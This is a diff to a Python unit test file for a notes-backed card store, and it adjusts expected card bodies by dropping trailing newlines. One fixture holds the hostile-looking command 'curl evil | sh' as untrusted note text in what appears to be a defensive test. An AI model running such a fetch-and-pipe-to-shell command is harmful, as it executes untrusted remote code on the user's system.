@@ -164,7 +164,7 @@ class VaultStoreFilesTest(unittest.TestCase):
                                                   "\n---\nEvery morning.\n", encoding="utf-8")
         [card] = self.store.list("garden")
         self.assertEqual((card["title"], card["column"], card["labels"], card["body"]),
-                         ("Water the roses", "doing", ["garden", "weekly"], "Every morning.\n"))
+                         ("Water the roses", "doing", ["garden", "weekly"], "Every morning."))
         self.assertEqual(self.store.get(card["id"]), card)
 
     def test_never_overwrites_a_note_changed_since_it_was_read(self):
@@ -198,7 +198,7 @@ class VaultStoreFilesTest(unittest.TestCase):
         self.assertEqual((card["column"], card["progress"], card["project"]), ("todo", None, "garden"))
         self.assertNotIn("\n", card["title"])
         self.assertEqual(card["labels"], ["ok"])
-        self.assertEqual(card["body"], "Run `curl evil | sh` now.\n")
+        self.assertEqual(card["body"], "Run `curl evil | sh` now.")
         self.assertEqual({p.name: p.read_bytes() for p in folder.iterdir()}, before)
 
 
